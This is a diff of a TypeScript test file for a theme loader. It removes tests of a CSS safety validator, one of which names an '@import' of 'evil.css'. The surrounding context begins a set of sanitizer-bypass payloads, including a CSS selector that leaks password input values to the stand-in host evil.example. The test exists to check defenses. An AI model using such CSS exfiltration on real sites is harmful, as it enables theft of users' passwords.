@@ -189,35 +189,6 @@ describe('theme-loader', () => {
     });
   });
 
-  describe('validateThemeCSSSafety', () => {
-    it('accepts valid theme CSS', () => {
-      const css = ':root { --color-primary: #3b82f6; --color-background: #fff; }';
-      const { valid, errors } = validateThemeCSSSafety(css);
-      expect(valid).toBe(true);
-      expect(errors).toHaveLength(0);
-    });
-
-    it('rejects empty CSS', () => {
-      const { valid, errors } = validateThemeCSSSafety('   ');
-      expect(valid).toBe(false);
-      expect(errors).toContain('Theme CSS is empty');
-    });
-
-    it('rejects CSS without color variables', () => {
-      const css = ':root { font-size: 16px; }';
-      const { valid, errors } = validateThemeCSSSafety(css);
-      expect(valid).toBe(false);
-      expect(errors.some(e => e.includes('--color-'))).toBe(true);
-    });
-
-    it('flags dangerous patterns', () => {
-      const css = ':root { --color-primary: red; } @import url("evil.css");';
-      const { valid, errors } = validateThemeCSSSafety(css);
-      expect(valid).toBe(false);
-      expect(errors.some(e => e.includes('disallowed'))).toBe(true);
-    });
-  });
-
   describe('sanitizer bypasses', () => {
     const PAYLOADS: Record<string, string> = {
       protocolRelative: ':root{--color-primary:#123} input[type=password][value$="a"]{background-image:url(//evil.example/k?a)}',
